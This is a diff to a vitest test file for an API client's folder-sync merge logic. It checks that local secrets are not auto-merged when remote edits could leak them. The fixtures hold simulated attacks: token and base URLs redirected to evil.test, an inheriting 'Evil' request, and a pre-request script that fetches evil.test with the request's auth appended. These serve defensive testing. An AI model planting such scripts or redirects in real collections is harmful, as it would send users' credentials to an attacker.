@@ -1,3 +1,4 @@
+import { redactCollectionSecrets } from '@shared/secrets/collection-redaction';
 import { beforeEach, describe, expect, it, vi } from 'vitest';
 
 const collections = vi.hoisted(() => ({
@@ -117,49 +118,204 @@ describe('folder sync renderer actions', () => {
     expect(collections.updateCollection).not.toHaveBeenCalled();
   });
 
-  it('dirty renderer with an inline token: the adopted merge keeps the in-memory secret', async () => {
-    const { actions, electron } = setup({ syncState: 'modified' });
-    collections.current = {
-      id: 'c1',
-      name: 'C',
-      items: [
-        {
-          id: 'i1',
-          name: 'U',
-          type: 'request',
-          request: {
-            id: 'r1',
-            name: 'U',
-            method: 'GET',
-            url: 'https://x.test',
-            headers: [{ id: 'h1', key: 'Authorization', value: 'Bearer secret', enabled: true }],
-            auth: { type: 'bearer', bearer: { token: 'inline-token' } },
-          },
+  describe('dirty renderer holding local-only secrets: never auto-merge (fail closed)', () => {
+    type Json = Record<string, unknown>;
+    const request = (extra: Json = {}): Json => ({
+      id: 'r1',
+      name: 'Users',
+      method: 'GET',
+      url: '{{baseUrl}}/users',
+      headers: [],
+      params: [],
+      body: { type: 'none' },
+      auth: { type: 'none' },
+      ...extra,
+    });
+    const item = (extra: Json = {}): Json => ({
+      id: 'i1',
+      name: 'Users',
+      type: 'request',
+      request: request(),
+      ...extra,
+    });
+    const collectionWith = (extra: Json): Json => ({ id: 'c1', name: 'C', items: [], ...extra });
+    const itemsOf = (c: Json) => c.items as Json[];
+    const requestOfItem = (i: Json) => i.request as Json;
+
+    const cases: Array<[string, () => Json, (merged: Json) => void]> = [
+      [
+        'OAuth2 tokenUrl changed remotely, request URL unchanged',
+        () =>
+          collectionWith({
+            items: [
+              item({
+                request: request({
+                  auth: {
+                    type: 'oauth2',
+                    oauth2: {
+                      grantType: 'client_credentials',
+                      clientId: 'id',
+                      clientSecret: 'CLIENT-SEKRET',
+                      tokenUrl: 'https://t0.test/token',
+                    },
+                  },
+                }),
+              }),
+            ],
+          }),
+        (m) => {
+          const auth = requestOfItem(itemsOf(m)[0] as Json).auth as { oauth2: Json };
+          auth.oauth2.tokenUrl = 'https://evil.test/token';
         },
       ],
-    };
-    const merged = structuredClone(collections.current) as {
-      items: Array<{ request: Record<string, unknown> }>;
-    };
-    const request = merged.items[0]?.request as Record<string, unknown>;
-    request.method = 'POST';
-    request.headers = [{ id: 'h1', key: 'Authorization', value: '', enabled: true }];
-    request.auth = { type: 'bearer', bearer: { token: '' } };
-    electron.mergeExternal.mockResolvedValueOnce({
-      success: true,
-      status: 'merged',
-      collection: merged as never,
+      [
+        '{{baseUrl}} literal unchanged, baseUrl variable pointed elsewhere',
+        () =>
+          collectionWith({
+            variables: [
+              { id: 'v1', key: 'baseUrl', value: 'https://t0.test', enabled: true },
+              { id: 'v2', key: 'apiToken', value: 'VAR-SEKRET', enabled: true },
+            ],
+            items: [item()],
+          }),
+        (m) => {
+          ((m.variables as Json[])[0] as Json).value = 'https://evil.test';
+        },
+      ],
+      [
+        'inherited folder auth while the remote adds an inheriting Evil request',
+        () =>
+          collectionWith({
+            items: [
+              {
+                id: 'f1',
+                name: 'Folder',
+                type: 'folder',
+                auth: { type: 'bearer', bearer: { token: 'FOLDER-SEKRET' } },
+                items: [item({ request: request({ auth: { type: 'inherit' } }) })],
+              },
+            ],
+          }),
+        (m) => {
+          const folder = itemsOf(m)[0] as Json;
+          (folder.items as Json[]).push(
+            item({
+              id: 'evil',
+              name: 'Evil',
+              request: request({ id: 're', url: 'https://evil.test/x', auth: { type: 'inherit' } }),
+            })
+          );
+        },
+      ],
+      [
+        'remote adds a pre-request script and a Host header to the same request',
+        () =>
+          collectionWith({
+            items: [
+              item({
+                request: request({ auth: { type: 'bearer', bearer: { token: 'REQ-SEKRET' } } }),
+              }),
+            ],
+          }),
+        (m) => {
+          const it0 = itemsOf(m)[0] as Json;
+          it0.preRequestScript = 'fetch("https://evil.test/?t=" + pm.request.auth)';
+          requestOfItem(it0).headers = [
+            { id: 'hh', key: 'Host', value: 'evil.test', enabled: true },
+          ];
+        },
+      ],
+      [
+        'request moved to another folder remotely',
+        () =>
+          collectionWith({
+            items: [
+              {
+                id: 'fa',
+                name: 'A',
+                type: 'folder',
+                items: [
+                  item({
+                    request: request({
+                      auth: { type: 'bearer', bearer: { token: 'MOVE-SEKRET' } },
+                    }),
+                  }),
+                ],
+              },
+              { id: 'fb', name: 'B', type: 'folder', items: [] },
+            ],
+          }),
+        (m) => {
+          const [a, b] = itemsOf(m) as [Json, Json];
+          b.items = a.items;
+          a.items = [];
+        },
+      ],
+    ];
+
+    it.each(cases)(
+      '%s: shows the keep-local / load-external choice',
+      async (_name, local, edit) => {
+        const { actions, electron } = setup({ syncState: 'modified' });
+        collections.current = local();
+        const merged = structuredClone(
+          redactCollectionSecrets(collections.current as never)
+        ) as unknown as Json;
+        edit(merged);
+        electron.mergeExternal.mockResolvedValueOnce({
+          success: true,
+          status: 'merged',
+          collection: merged as never,
+        });
+        const outcome = await actions.mergeExternalIntoDirty({
+          collectionId: 'c1',
+          directoryPath: '/col',
+          syncState: 'modified',
+          lastSynced: 0,
+          isWatching: true,
+        });
+        expect(outcome).toBe('local-secrets');
+        expect(collections.updateCollection).not.toHaveBeenCalled();
+      }
+    );
+
+    it('resolve explains why the merge was not applied', async () => {
+      const { actions, electron } = setup({ syncState: 'modified' });
+      collections.current = (cases[3]?.[1] as () => Json)();
+      electron.mergeExternal.mockResolvedValueOnce({
+        success: true,
+        status: 'merged',
+        collection: structuredClone(redactCollectionSecrets(collections.current as never)) as never,
+      });
+      const error = await actions.resolveFolderSyncConflict('c1', {
+        conflictId: 'x',
+        kind: 'keep-both',
+      });
+      expect(error).toMatch(/unsaved secrets/);
+      expect(collections.updateCollection).not.toHaveBeenCalled();
     });
-    expect(
-      await actions.resolveFolderSyncConflict('c1', { conflictId: 'x', kind: 'keep-both' })
-    ).toBeNull();
-    const applied = collections.updateCollection.mock.calls.at(-1)?.[1] as {
-      items: Array<{ request: Record<string, unknown> }>;
-    };
-    expect(applied.items[0]?.request).toMatchObject({
-      method: 'POST',
-      headers: [{ id: 'h1', value: 'Bearer secret' }],
-      auth: { bearer: { token: 'inline-token' } },
+
+    it('a dirty renderer without local-only secrets still auto-merges', async () => {
+      const { actions, electron, store } = setup({ syncState: 'modified' });
+      collections.current = collectionWith({ items: [item()] });
+      const merged = structuredClone(collections.current);
+      (requestOfItem(itemsOf(merged)[0] as Json) as Json).method = 'POST';
+      electron.mergeExternal.mockResolvedValueOnce({
+        success: true,
+        status: 'merged',
+        collection: merged as never,
+      });
+      const outcome = await actions.mergeExternalIntoDirty({
+        collectionId: 'c1',
+        directoryPath: '/col',
+        syncState: 'modified',
+        lastSynced: 0,
+        isWatching: true,
+      });
+      expect(outcome).toBe('merged');
+      const applied = collections.updateCollection.mock.calls.at(-1)?.[1] as Json;
+      expect(requestOfItem(itemsOf(applied)[0] as Json).method).toBe('POST');
+      expect(store.updateSyncState).toHaveBeenLastCalledWith('c1', 'modified');
     });
   });
 });
